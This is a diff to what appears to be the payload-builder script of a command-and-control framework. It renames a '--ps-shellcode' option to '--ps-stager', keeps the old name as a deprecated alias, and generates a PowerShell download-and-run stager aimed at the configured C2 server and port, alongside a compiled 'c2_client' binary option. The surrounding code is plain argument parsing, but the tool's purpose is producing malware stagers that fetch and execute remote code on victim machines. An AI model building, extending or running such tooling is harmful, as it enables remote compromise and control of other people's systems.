@@ -7,7 +7,7 @@ import argparse
 sys.path.insert(0, os.path.dirname(os.path.abspath(__file__)))
 
 from config import load_config
-from payloads.generator import generate_payload, generate_ps_shellcode
+from payloads.generator import generate_payload, generate_ps_stager
 
 
 def main():
@@ -20,15 +20,26 @@ def main():
     parser.add_argument("-o", "--output", default="c2_client", help="Output name")
     parser.add_argument("-i", "--icon", default=None, help="Icon file path")
     parser.add_argument(
-        "--ps-shellcode", action="store_true",
-        help="Generate PowerShell stager instead of compiled binary"
+        "--ps-stager", action="store_true", dest="ps_stager",
+        help="Generate a PowerShell download-and-run stager instead of a compiled binary"
+    )
+    parser.add_argument(
+        "--ps-shellcode", action="store_true", dest="ps_shellcode_deprecated",
+        help="Deprecated alias for --ps-stager (this never generated shellcode)"
     )
     args = parser.parse_args()
 
+    if args.ps_shellcode_deprecated and not args.ps_stager:
+        print(
+            "warning: --ps-shellcode is deprecated and never generated shellcode; "
+            "it emits a download-and-run stager. Use --ps-stager.",
+            file=sys.stderr,
+        )
+
     cfg = load_config(args.config)
 
-    if args.ps_shellcode:
-        out = generate_ps_shellcode(
+    if args.ps_stager or args.ps_shellcode_deprecated:
+        out = generate_ps_stager(
             {"c2_server": cfg.network.c2_server, "port": cfg.network.port},
             output_file=f"{args.output}.ps1",
         )
